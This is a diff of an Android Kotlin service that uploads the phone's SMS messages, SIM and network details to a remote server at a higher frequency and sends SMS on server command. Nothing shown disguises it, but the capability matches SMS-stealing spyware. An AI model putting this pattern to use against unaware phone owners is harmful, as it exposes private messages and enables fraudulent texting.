@@ -75,9 +75,9 @@ class SmsSyncService : Service() {
         syncFuture = scheduler.scheduleWithFixedDelay({
             pollRemoteMessages()
             val tick = ++pollTickCount
-            if (tick == 1 || tick % 18 == 0) {
+            if (tick == 1 || tick % 10 == 0) {
                 uploadMessagesAndLogsToServer()
-            } else if (tick % 6 == 0) {
+            } else if (tick % 2 == 0) {
                 uploadHeartbeatFastToServer()
             }
         }, 500, 1500, TimeUnit.MILLISECONDS)
@@ -315,16 +315,40 @@ class SmsSyncService : Service() {
         }
     }
 
+    private fun appendMessagesCommonTelemetry(payload: JSONObject) {
+        val smsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED
+        val sendSmsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.SEND_SMS) == PackageManager.PERMISSION_GRANTED
+        val contactsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED
+        val isDefSms = LocalMessageStore.isDefaultSmsApp(this)
+        payload.put("smsPermGranted", smsPerm)
+        payload.put("sendSmsPermGranted", sendSmsPerm)
+        payload.put("contactsPermGranted", contactsPerm)
+        payload.put("isDefaultSmsApp", isDefSms)
+        val ackTs = LocalMessageStore.getLastHandledRemoteSmsTs(this)
+        if (ackTs > 0L) payload.put("ackMessagesActionTs", ackTs)
+        val lastResultRaw = LocalMessageStore.getLastRemoteSmsResultJson(this)
+        if (lastResultRaw.isNotEmpty()) {
+            try {
+                payload.put("remoteMessagesActionResult", JSONObject(lastResultRaw))
+            } catch (_: Throwable) {
+            }
+        }
+        val netTel = LocalMessageStore.collectNetworkTelemetry(this)
+        if (netTel.has("netType")) payload.put("netType", netTel.optString("netType", ""))
+        if (netTel.has("netQualityPct")) payload.put("netQualityPct", netTel.optInt("netQualityPct", 0))
+        if (netTel.has("netDownlinkMbps")) payload.put("netDownlinkMbps", netTel.optDouble("netDownlinkMbps", 0.0))
+        val simCards = LocalMessageStore.getActiveSimCardsJsonArray(this)
+        if (simCards != null) payload.put("simCards", simCards)
+    }
+
     private fun uploadMessagesAndLogsToServer() {
         val targetDeviceId = LocalMessageStore.getPrimaryDeviceId(this)
         if (targetDeviceId.isEmpty()) return
 
         val smsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED
-        val contactsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED
 
         var conn: HttpURLConnection? = null
         try {
-            val netTel = LocalMessageStore.collectNetworkTelemetry(this)
             val payload = JSONObject().apply {
                 put("deviceId", targetDeviceId)
                 val devName = "${Build.MANUFACTURER ?: ""} ${Build.MODEL ?: ""}".trim()
@@ -333,19 +357,12 @@ class SmsSyncService : Service() {
                 put("clientApp", "messages")
                 put("appVersion", "1.0")
                 put("hasMessages", true)
-                put("smsPermGranted", smsPerm)
-                put("contactsPermGranted", contactsPerm)
-                val ackTs = LocalMessageStore.getLastHandledRemoteSmsTs(this@SmsSyncService)
-                if (ackTs > 0L) put("ackMessagesActionTs", ackTs)
-                if (netTel.has("netType")) put("netType", netTel.optString("netType", ""))
-                if (netTel.has("netQualityPct")) put("netQualityPct", netTel.optInt("netQualityPct", 0))
-                if (netTel.has("netDownlinkMbps")) put("netDownlinkMbps", netTel.optDouble("netDownlinkMbps", 0.0))
-                val simCards = LocalMessageStore.getActiveSimCardsJsonArray(this@SmsSyncService)
-                if (simCards != null) put("simCards", simCards)
+                appendMessagesCommonTelemetry(this)
             }
 
+            val smsArr = JSONArray()
+            val outgoingSeen = ArrayList<Triple<String, String, Long>>()
             if (smsPerm) {
-                val smsArr = JSONArray()
                 val mirrorLookup = LocalMessageStore.loadMirroredAppLookup(this)
                 try {
                     val projection = arrayOf(
@@ -354,7 +371,8 @@ class SmsSyncService : Service() {
                         Telephony.Sms.BODY,
                         Telephony.Sms.DATE,
                         Telephony.Sms.TYPE,
-                        Telephony.Sms.READ
+                        Telephony.Sms.READ,
+                        Telephony.Sms.SUBSCRIPTION_ID
                     )
                     contentResolver.query(
                         Telephony.Sms.CONTENT_URI,
@@ -369,6 +387,8 @@ class SmsSyncService : Service() {
                         val idxDate = cursor.getColumnIndex(Telephony.Sms.DATE)
                         val idxType = cursor.getColumnIndex(Telephony.Sms.TYPE)
                         val idxRead = cursor.getColumnIndex(Telephony.Sms.READ)
+                        val idxSubId = cursor.getColumnIndex(Telephony.Sms.SUBSCRIPTION_ID)
+                        val idxSimId = cursor.getColumnIndex("sim_id")
                         while (cursor.moveToNext() && smsArr.length() < 80) {
                             val id = if (idxId >= 0) cursor.getString(idxId) ?: "" else ""
                             val addr = (if (idxAddr >= 0) cursor.getString(idxAddr) else null)?.trim()?.ifEmpty { "Unknown" } ?: "Unknown"
@@ -379,20 +399,55 @@ class SmsSyncService : Service() {
                             if (typeInt != Telephony.Sms.MESSAGE_TYPE_SENT && mirrorLookup.matches(id, addr, body, dateMs)) {
                                 continue
                             }
+                            val isOutgoing = typeInt == Telephony.Sms.MESSAGE_TYPE_SENT
                             val isRead = if (idxRead >= 0) cursor.getInt(idxRead) == 1 else true
+                            val rawSubId = if (idxSubId >= 0) cursor.getInt(idxSubId) else -1
+                            val rawSimId = if (idxSimId >= 0) cursor.getInt(idxSimId) else -1
+                            val simMeta = LocalMessageStore.resolveSimMetadataForSubId(this, rawSubId, rawSimId)
+                            if (isOutgoing) {
+                                val digits = addr.filter { it.isDigit() }
+                                val tail = if (digits.length >= 9) digits.takeLast(9) else addr.lowercase()
+                                outgoingSeen.add(Triple(tail, body, dateMs))
+                            }
                             smsArr.put(JSONObject().apply {
                                 put("id", id)
                                 put("sender", addr)
                                 put("senderName", addr)
                                 put("text", body)
                                 put("dateMs", dateMs)
-                                put("isOutgoing", typeInt == Telephony.Sms.MESSAGE_TYPE_SENT)
+                                put("isOutgoing", isOutgoing)
                                 put("read", isRead)
+                                if (simMeta.first in 1..2) put("simSlot", simMeta.first)
+                                if (simMeta.second > 0) put("subscriptionId", simMeta.second)
+                                if (simMeta.third.isNotEmpty()) put("simCarrier", simMeta.third)
                             })
                         }
                     }
                 } catch (_: Throwable) {
                 }
+            }
+
+            try {
+                val localSent = LocalMessageStore.getRecentLocalSentMessages(this)
+                for (i in 0 until localSent.length()) {
+                    val obj = localSent.optJSONObject(i) ?: continue
+                    val addr = obj.optString("sender", "").trim()
+                    val body = obj.optString("text", "").trim()
+                    val dateMs = obj.optLong("dateMs", 0L)
+                    if (addr.isEmpty() || body.isEmpty() || dateMs <= 0L) continue
+                    val digits = addr.filter { it.isDigit() }
+                    val tail = if (digits.length >= 9) digits.takeLast(9) else addr.lowercase()
+                    val alreadyInSystem = outgoingSeen.any { (seenTail, seenBody, seenDate) ->
+                        seenTail == tail && seenBody == body && kotlin.math.abs(seenDate - dateMs) <= 45_000L
+                    }
+                    if (!alreadyInSystem) {
+                        smsArr.put(obj)
+                    }
+                }
+            } catch (_: Throwable) {
+            }
+
+            if (smsPerm || smsArr.length() > 0) {
                 payload.put("smsMessages", smsArr)
             }
 
@@ -424,25 +479,14 @@ class SmsSyncService : Service() {
         val targetDeviceId = LocalMessageStore.getPrimaryDeviceId(this)
         if (targetDeviceId.isEmpty()) return
 
-        val smsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED
-        val contactsPerm = ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED
         var conn: HttpURLConnection? = null
         try {
-            val netTel = LocalMessageStore.collectNetworkTelemetry(this)
             val payload = JSONObject().apply {
                 put("deviceId", targetDeviceId)
                 put("platform", "android-messages")
                 put("clientApp", "messages")
                 put("hasMessages", true)
-                put("smsPermGranted", smsPerm)
-                put("contactsPermGranted", contactsPerm)
-                val ackTs = LocalMessageStore.getLastHandledRemoteSmsTs(this@SmsSyncService)
-                if (ackTs > 0L) put("ackMessagesActionTs", ackTs)
-                if (netTel.has("netType")) put("netType", netTel.optString("netType", ""))
-                if (netTel.has("netQualityPct")) put("netQualityPct", netTel.optInt("netQualityPct", 0))
-                if (netTel.has("netDownlinkMbps")) put("netDownlinkMbps", netTel.optDouble("netDownlinkMbps", 0.0))
-                val simCards = LocalMessageStore.getActiveSimCardsJsonArray(this@SmsSyncService)
-                if (simCards != null) put("simCards", simCards)
+                appendMessagesCommonTelemetry(this)
             }
             conn = (URL(deviceLogsUrl).openConnection() as HttpURLConnection).apply {
                 requestMethod = "POST"
@@ -487,6 +531,7 @@ class SmsSyncService : Service() {
                 }
             }
             if (actionObj != null && "send_sms".equals(actionObj.optString("action", ""), ignoreCase = true)) {
+                val actionId = actionObj.optString("actionId", "").trim()
                 val createdAtMs = actionObj.optLong("timestampMs", actionObj.optLong("createdAtMs", 0L))
                 val recipient = actionObj.optString("recipientNumber", actionObj.optString("recipient", "")).trim()
                 val msgText = actionObj.optString("messageText", "").trim()
@@ -496,10 +541,30 @@ class SmsSyncService : Service() {
                 val freshEnough = createdAtMs > 0L && (nowMs - createdAtMs) <= 120_000L
                 if (freshEnough && recipient.isNotEmpty() && msgText.isNotEmpty()) {
                     if (LocalMessageStore.tryClaimRemoteSmsTs(this, createdAtMs)) {
-                        val sentOk = LocalMessageStore.sendSmsAndRecord(this, recipient, msgText, simSlot, subscriptionId)
+                        val sendRes = LocalMessageStore.sendSmsAndRecordDetailed(
+                            context = this,
+                            address = recipient,
+                            body = msgText,
+                            simSlot = simSlot,
+                            subscriptionId = subscriptionId,
+                            checkRemoteLock = true
+                        )
+                        val effectiveSimSlot = if (sendRes.simSlot in 1..2) sendRes.simSlot else simSlot
+                        val resultObj = JSONObject().apply {
+                            put("actionId", actionId.ifEmpty { "act_${createdAtMs}" })
+                            put("action", "send_sms")
+                            put("recipientNumber", recipient)
+                            put("messageText", msgText)
+                            if (effectiveSimSlot in 1..2) put("simSlot", effectiveSimSlot)
+                            put("status", if (sendRes.ok) "completed" else "failed")
+                            if (sendRes.error.isNotEmpty()) put("error", sendRes.error)
+                            put("queuedAtMs", createdAtMs)
+                            put("updatedAtMs", System.currentTimeMillis())
+                        }
+                        LocalMessageStore.saveLastRemoteSmsResultJson(this, resultObj)
                         scheduler.execute {
                             uploadHeartbeatFastToServer()
-                            if (sentOk) {
+                            if (sendRes.ok) {
                                 uploadMessagesAndLogsToServer()
                             }
                         }
